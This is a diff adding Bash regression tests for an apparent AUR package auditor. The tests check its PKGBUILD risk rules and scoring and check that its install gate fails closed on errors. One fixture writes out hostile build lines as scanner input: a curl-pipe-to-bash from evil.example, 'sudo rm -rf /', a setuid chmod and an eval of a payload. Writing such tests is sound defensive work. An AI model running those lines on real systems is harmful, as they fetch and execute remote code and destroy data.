@@ -479,6 +479,96 @@ EOF
     assert_eq "false" "$(json_field "$out_vcs" 'any(.findings[]; .id == "P7")')" "multi-line SKIP exempt for VCS"
 }
 
+# 表驱动补齐此前无直接断言的规则：P9 / P5 / P8 / M2 / 分数封顶。
+test_analyzer_rules_table_driven() {
+    local tmp="$TMP_ROOT/analyzer-table" rc=0
+    mkdir -p "$tmp"
+    local meta_ok='{"NumVotes":5,"Popularity":5.0,"OutOfDate":null,"Maintainer":"alice"}'
+    local case_name body meta out expected_id expected_score
+    local -a cases=(p9_eval p9_base64 p5_vcs_no_rev p8_external_script \
+        m2_missing m2_orphan score_cap)
+
+    for case_name in "${cases[@]}"; do
+        rc=0
+        case "${case_name}" in
+            p9_eval)
+                printf -v body '%s\n' \
+                    'pkgname=demo-p9' 'pkgver=1' 'pkgrel=1' \
+                    "source=('https://github.com/x/demo.tar.gz')" \
+                    "sha256sums=('abc123')" \
+                    'build() {' '  eval "$PAYLOAD"' '}'
+                meta="${meta_ok}"; expected_id=P9; expected_score=30 ;;
+            p9_base64)
+                printf -v body '%s\n' \
+                    'pkgname=demo-p9b64' 'pkgver=1' 'pkgrel=1' \
+                    "source=('https://github.com/x/demo.tar.gz')" \
+                    "sha256sums=('abc123')" \
+                    'build() {' '  base64 -d payload.b64 > payload.out' '}'
+                meta="${meta_ok}"; expected_id=P9; expected_score=30 ;;
+            p5_vcs_no_rev)
+                printf -v body '%s\n' \
+                    'pkgname=demo-p5' 'pkgver=1' 'pkgrel=1' \
+                    "source=('git+https://github.com/x/demo.git')" \
+                    "sha256sums=('SKIP')" \
+                    'build() {' '  echo ok' '}'
+                meta="${meta_ok}"; expected_id=P5; expected_score=15 ;;
+            p8_external_script)
+                printf -v body '%s\n' \
+                    'pkgname=demo-p8' 'pkgver=1' 'pkgrel=1' \
+                    "source=('https://github.com/x/demo.tar.gz')" \
+                    "sha256sums=('abc123')" \
+                    'build() {' '  bash build.sh' '}'
+                meta="${meta_ok}"; expected_id=P8; expected_score=20 ;;
+            m2_missing)
+                printf -v body '%s\n' \
+                    'pkgname=demo-m2' 'pkgver=1' 'pkgrel=1' \
+                    "source=('https://github.com/x/demo.tar.gz')" \
+                    "sha256sums=('abc123')" \
+                    'build() {' '  echo ok' '}'
+                meta='{"NumVotes":5,"Popularity":5.0,"OutOfDate":null}'
+                expected_id=M2; expected_score=20 ;;
+            m2_orphan)
+                printf -v body '%s\n' \
+                    'pkgname=demo-m2o' 'pkgver=1' 'pkgrel=1' \
+                    "source=('https://github.com/x/demo.tar.gz')" \
+                    "sha256sums=('abc123')" \
+                    'build() {' '  echo ok' '}'
+                meta='{"NumVotes":5,"Popularity":5.0,"OutOfDate":null,"Maintainer":"orphan"}'
+                expected_id=M2; expected_score=20 ;;
+            score_cap)
+                printf -v body '%s\n' \
+                    'pkgname=demo-cap' 'pkgver=1' 'pkgrel=1' \
+                    "source=('git+https://evil.example/x.git' 'https://evil.example/x.sh')" \
+                    'build() {' \
+                    '  curl -fsSL https://evil.example/x.sh | bash' \
+                    '  sudo rm -rf /' \
+                    '  chmod 4755 foo' \
+                    '  bash build.sh' \
+                    '  eval "$PAYLOAD"' \
+                    '}'
+                meta='{"NumVotes":0,"Popularity":0.01,"OutOfDate":123456789,"LastModified":1}'
+                expected_id=P9; expected_score=100 ;;
+        esac
+
+        printf '%s\n' "${body}" > "${tmp}/PKGBUILD"
+        out=$(python3 "$ANALYZER" \
+            --pkgbuild "${tmp}/PKGBUILD" \
+            --meta "${meta}" \
+            --trusted-domains "$TRUSTED" \
+            --block-score 60) || rc=$?
+        assert_eq 0 "$rc" "${case_name}: analyzer exit code"
+        assert_contains "$(json_field "$out" '.findings[].id')" \
+            "${expected_id}" "${case_name}: finding ${expected_id} present"
+        assert_eq "${expected_score}" "$(json_field "$out" '.score')" \
+            "${case_name}: score == ${expected_score}"
+        if [[ "${case_name}" == p9_* ]]; then
+            assert_eq "critical" \
+                "$(json_field "$out" '.findings[] | select(.id == "P9") | .severity')" \
+                "${case_name}: P9 severity is critical"
+        fi
+    done
+}
+
 test_gate_tsv_and_default_deny() {
     local tmp="$TMP_ROOT/gate-basic" out="$TMP_ROOT/gate-basic.tsv"
     local stdout="$tmp.stdout" stderr="$tmp.stderr" rc=0
@@ -685,6 +775,97 @@ test_gate_internal_error_exit3_no_tsv() {
         printf '    [FAIL] partial TSV written when both sources unavailable\n' >&2
     else
         printf '    [OK] no TSV when both sources unavailable\n'
+    fi
+}
+
+# 回归：报告目录不可写时，aur_check_one 返回 3 必须被 gate 正确传播。
+# 修复前 aur_gate_audit_one 在 `if ! cmd` 中取 $? 得到 0，写出空结论行并放行。
+test_gate_unwritable_report_exit3_no_tsv() {
+    local tmp="$TMP_ROOT/gate-unwritable-report" rc=0
+    local out="$tmp/out.tsv"
+    local sentinel=$'sentinel\tALLOW\t0\t'
+    mkdir -p "$tmp/cache" "$tmp/reports"
+    printf '%s\n' "${sentinel}" > "$out"
+    chmod 500 "$tmp/reports"
+    AUR_AUDIT_FIXTURE_DIR="$FIXTURES" \
+    AUR_AUDIT_CACHE_DIR="$tmp/cache" \
+    AUR_AUDIT_REPORT_DIR="$tmp/reports" \
+        bash "$AUDIT" gate --out "$out" demo-safe \
+        </dev/null >"$tmp/stdout" 2>"$tmp/stderr" || rc=$?
+    chmod 700 "$tmp/reports"
+
+    assert_eq 3 "$rc" "gate with unwritable report dir exits 3 (fail-closed)"
+    assert_eq "${sentinel}" "$(cat "$out")" "pre-existing TSV sentinel unchanged on audit failure"
+    assert_contains "$(cat "$tmp/stderr")" "报告/缓存写入失败" "report write failure logged"
+    if grep -q '^demo-safe[[:space:]]' "$out"; then
+        ASSERT_FAILED=true
+        printf '    [FAIL] failed audit still produced a TSV row for demo-safe\n' >&2
+    else
+        printf '    [OK] no TSV row for failed audit\n'
+    fi
+}
+
+# 回归：分析器缺失（内部故障）时 gate 必须返回 3 且不写 TSV。
+# 用临时副本替换 AUR_ANALYZER 指向不存在的文件，避免触碰仓库内真实分析器。
+test_gate_missing_analyzer_exit3_no_tsv() {
+    local tmp="$TMP_ROOT/gate-missing-analyzer" rc=0
+    local out="$tmp/out.tsv"
+    mkdir -p "$tmp/cache" "$tmp/reports"
+    local audit_copy="$tmp/aur-audit-noanalyzer.sh"
+    sed -e "s|^PROJECT_ROOT=.*|PROJECT_ROOT=\"${PROJECT_ROOT}\"|" \
+        -e "s|^AUR_ANALYZER=.*|AUR_ANALYZER=\"${tmp}/no-such-analyzer.py\"|" \
+        "$AUDIT" > "$audit_copy"
+    chmod +x "$audit_copy"
+    AUR_AUDIT_FIXTURE_DIR="$FIXTURES" \
+    AUR_AUDIT_CACHE_DIR="$tmp/cache" \
+    AUR_AUDIT_REPORT_DIR="$tmp/reports" \
+        bash "$audit_copy" gate --out "$out" demo-safe \
+        </dev/null >"$tmp/stdout" 2>"$tmp/stderr" || rc=$?
+
+    assert_eq 3 "$rc" "gate with missing analyzer exits 3 (fail-closed)"
+    if [[ -e "$out" ]]; then
+        ASSERT_FAILED=true
+        printf '    [FAIL] TSV written despite missing analyzer\n' >&2
+    else
+        printf '    [OK] no TSV written when analyzer missing\n'
+    fi
+    assert_contains "$(cat "$tmp/stderr")" "静态分析器执行失败" "analyzer failure logged"
+}
+
+# 回归：缓存必须在报告之后提交；报告写失败不得留下可用缓存。
+test_save_outputs_report_failure_no_cache() {
+    local tmp="$TMP_ROOT/save-outputs-order" rc1=0 rc2=0
+    mkdir -p "$tmp/cache" "$tmp/reports"
+    chmod 500 "$tmp/reports"
+    AUR_AUDIT_FIXTURE_DIR="$FIXTURES" \
+    AUR_AUDIT_CACHE_DIR="$tmp/cache" \
+    AUR_AUDIT_REPORT_DIR="$tmp/reports" \
+        bash "$AUDIT" check demo-safe --json >"$tmp/out1" 2>"$tmp/err1" || rc1=$?
+    chmod 700 "$tmp/reports"
+    assert_eq 3 "$rc1" "check with unwritable report dir exits 3"
+
+    local cache_file
+    cache_file=$(find "$tmp/cache" -type f -name '*.json' -print -quit 2>/dev/null || true)
+    if [[ -n "${cache_file}" ]]; then
+        ASSERT_FAILED=true
+        printf '    [FAIL] cache committed before report: %s\n' "${cache_file}" >&2
+    else
+        printf '    [OK] no cache left after report write failure\n'
+    fi
+
+    # 报告目录恢复后再次运行：不得因上一轮残留缓存而静默成功且无 JSON 证据。
+    AUR_AUDIT_FIXTURE_DIR="$FIXTURES" \
+    AUR_AUDIT_CACHE_DIR="$tmp/cache" \
+    AUR_AUDIT_REPORT_DIR="$tmp/reports" \
+        bash "$AUDIT" check demo-safe --json >"$tmp/out2" 2>"$tmp/err2" || rc2=$?
+    assert_eq 0 "$rc2" "second check after report dir repair exits 0"
+    local report
+    report=$(find "$tmp/reports" -type f -name '*_demo-safe.json' -print -quit 2>/dev/null || true)
+    if [[ -n "${report}" ]] && jq -e . "${report}" >/dev/null 2>&1; then
+        printf '    [OK] report regenerated; no silent stale-cache success\n'
+    else
+        ASSERT_FAILED=true
+        printf '    [FAIL] report missing after repair; stale cache reused silently\n' >&2
     fi
 }
 
@@ -896,6 +1077,120 @@ test_pkg_sync_gate_failure_fail_closed() {
         "aur-audit: skipped=[demo-risky,demo-safe]" "all AUR packages recorded as skipped"
 }
 
+# 回归：真实闸门因报告写入失败而故障，pkg.sh sync 不得把包交给 yay。
+test_pkg_sync_unwritable_report_fail_closed() {
+    local d="$TMP_ROOT/pkg-sync-unwritable-report" rc=0
+    mkdir -p "$d" "$d/reports"
+    printf 'demo-installed 1.0-1\n' > "$d/explicit-installed"
+    printf 'demo-installed 1.0-1\n' > "$d/aur-installed"
+    : > "$d/pacman.txt"
+    printf 'demo-safe\n' > "$d/aur.txt"
+    pkg_make_config "$d"
+    pkg_make_inventory "$d"
+    pkg_make_shims "$d"
+
+    chmod 500 "$d/reports"
+    pkg_run "$d" sync --yes </dev/null >"$d/stdout" 2>"$d/stderr" || rc=$?
+    chmod 700 "$d/reports"
+
+    assert_eq 0 "$rc" "pkg.sh sync exit code on auditor failure"
+    if grep -qE '^yay -S ' "$d/calls.log"; then
+        ASSERT_FAILED=true
+        printf '    [FAIL] AUR install proceeded after report write failure\n' >&2
+    else
+        printf '    [OK] no yay -S after report write failure\n'
+    fi
+    assert_contains "$(cat "$d/ops-log.md" 2>/dev/null)" \
+        "aur-audit: skipped=[demo-safe]" "failed package recorded as skipped"
+    assert_contains "$(cat "$d/stdout" "$d/stderr")" "ERROR" "auditor failure logged as ERROR"
+}
+
+# 回归：TSV 行必须带非空 pkg/score 与合法 verdict；空 reason 不再是唯一放行条件。
+test_pkg_consumer_rejects_invalid_tsv_rows() {
+    local d="$TMP_ROOT/pkg-consumer-invalid-tsv" rc=0
+    mkdir -p "$d"
+    printf 'demo-installed 1.0-1\n' > "$d/explicit-installed"
+    printf 'demo-installed 1.0-1\n' > "$d/aur-installed"
+    : > "$d/pacman.txt"
+    printf 'goodpkg\nbad-verdict\nbad-score\nbad-enum\n' > "$d/aur.txt"
+    pkg_make_config "$d"
+    pkg_make_inventory "$d"
+    pkg_make_shims "$d"
+
+    local fake_gate="$d/fake-gate.sh" pkg_copy="$d/pkg-fakegate.sh"
+    cat > "$fake_gate" <<'EOF'
+#!/usr/bin/env bash
+set -euo pipefail
+out=""
+while (( $# > 0 )); do
+    case "$1" in
+        --out) out="$2"; shift 2 ;;
+        *) shift ;;
+    esac
+done
+[[ -n "${out}" ]] || exit 2
+{
+    printf 'goodpkg\tALLOW\t10\t\n'
+    printf 'bad-verdict\t\t10\t\n'
+    printf 'bad-score\tALLOW\t\t\n'
+    printf 'bad-enum\tMAYBE\t10\t\n'
+} > "${out}"
+exit 0
+EOF
+    chmod +x "$fake_gate"
+    sed -e "s|^PROJECT_ROOT=.*|PROJECT_ROOT=\"${PROJECT_ROOT}\"|" \
+        -e "s|^AUR_AUDIT_BIN=.*|AUR_AUDIT_BIN=\"${fake_gate}\"|" \
+        "${PROJECT_ROOT}/scripts/pkg.sh" > "$pkg_copy"
+    chmod +x "$pkg_copy"
+
+    PKG_BIN="$pkg_copy" pkg_run "$d" sync --yes </dev/null >"$d/stdout" 2>"$d/stderr" || rc=$?
+    assert_eq 0 "$rc" "pkg.sh sync with malformed TSV rows exits 0"
+    local yay_line p
+    yay_line=$(grep -E '^yay -S ' "$d/calls.log" || true)
+    assert_contains "$yay_line" "goodpkg" "valid row still approved"
+    for p in bad-verdict bad-score bad-enum; do
+        if [[ "$yay_line" == *"${p}"* ]]; then
+            ASSERT_FAILED=true
+            printf '    [FAIL] invalid TSV row approved for %s\n' "$p" >&2
+        else
+            printf '    [OK] invalid TSV row skipped for %s\n' "$p"
+        fi
+    done
+    assert_contains "$(cat "$d/ops-log.md" 2>/dev/null)" \
+        "aur-audit: skipped=[bad-verdict,bad-score,bad-enum]" \
+        "invalid TSV rows recorded as skipped"
+    assert_contains "$(cat "$d/stdout" "$d/stderr")" "TSV 行无效" \
+        "invalid TSV rows logged as ERROR"
+}
+
+# 回归：被拒绝的 AUR 包若没有旧版本记录，post-verify 必须 fail-closed。
+test_pkg_update_missing_old_version_fails_closed() {
+    local d="$TMP_ROOT/pkg-update-noold" rc=0
+    mkdir -p "$d"
+    printf 'demo-installed 1.0-1\n' > "$d/explicit-installed"
+    printf 'demo-safe 1.0-1\n' > "$d/aur-installed"
+    printf 'demo-safe\n' > "$d/quq"
+    : > "$d/version-demo-safe"    # pacman -Q 返回空版本
+    : > "$d/pacman.txt"
+    : > "$d/aur.txt"
+    pkg_make_config "$d"
+    pkg_make_inventory "$d"
+    pkg_make_shims "$d"
+
+    PKG_AUDIT_CONFIG='bad;path' pkg_run "$d" update --yes \
+        </dev/null >"$d/stdout" 2>"$d/stderr" || rc=$?
+    if (( rc != 0 )); then
+        printf '    [OK] update fails closed when old version missing (rc=%s)\n' "$rc"
+    else
+        ASSERT_FAILED=true
+        printf '    [FAIL] update returned 0 with missing old version\n' >&2
+    fi
+    assert_contains "$(cat "$d/stdout" "$d/stderr")" \
+        "post-verify 缺少旧版本记录" "missing old version logged as ERROR"
+    assert_contains "$(cat "$d/ops-log.md" 2>/dev/null)" \
+        "aur-audit: post-verify failed" "LOG_SUMMARY marks post-verify failure"
+}
+
 test_pkg_update_gate_failure_fail_closed() {
     local d="$TMP_ROOT/pkg-update-error" rc=0
     mkdir -p "$d" "$d/fixtures"
@@ -1067,6 +1362,18 @@ if should_run test_pkg_update_gate_failure_fail_closed; then
     run_test test_pkg_update_gate_failure_fail_closed test_pkg_update_gate_failure_fail_closed
 fi
 
+if should_run test_pkg_sync_unwritable_report_fail_closed; then
+    run_test test_pkg_sync_unwritable_report_fail_closed test_pkg_sync_unwritable_report_fail_closed
+fi
+
+if should_run test_pkg_consumer_rejects_invalid_tsv_rows; then
+    run_test test_pkg_consumer_rejects_invalid_tsv_rows test_pkg_consumer_rejects_invalid_tsv_rows
+fi
+
+if should_run test_pkg_update_missing_old_version_fails_closed; then
+    run_test test_pkg_update_missing_old_version_fails_closed test_pkg_update_missing_old_version_fails_closed
+fi
+
 if should_run test_pkg_sync_disabled_config_bypass; then
     run_test test_pkg_sync_disabled_config_bypass test_pkg_sync_disabled_config_bypass
 fi
@@ -1097,6 +1404,18 @@ fi
 
 if should_run test_gate_internal_error_exit3_no_tsv; then
     run_test test_gate_internal_error_exit3_no_tsv test_gate_internal_error_exit3_no_tsv
+fi
+
+if should_run test_gate_unwritable_report_exit3_no_tsv; then
+    run_test test_gate_unwritable_report_exit3_no_tsv test_gate_unwritable_report_exit3_no_tsv
+fi
+
+if should_run test_gate_missing_analyzer_exit3_no_tsv; then
+    run_test test_gate_missing_analyzer_exit3_no_tsv test_gate_missing_analyzer_exit3_no_tsv
+fi
+
+if should_run test_save_outputs_report_failure_no_cache; then
+    run_test test_save_outputs_report_failure_no_cache test_save_outputs_report_failure_no_cache
 fi
 
 if should_run test_gate_unknown_source_escalates; then
@@ -1161,6 +1480,10 @@ fi
 
 if should_run test_analyzer_multiline_skip_still_p7; then
     run_test test_analyzer_multiline_skip_still_p7 test_analyzer_multiline_skip_still_p7
+fi
+
+if should_run test_analyzer_rules_table_driven; then
+    run_test test_analyzer_rules_table_driven test_analyzer_rules_table_driven
 fi
 
 printf '\n----------------------------------------\n'
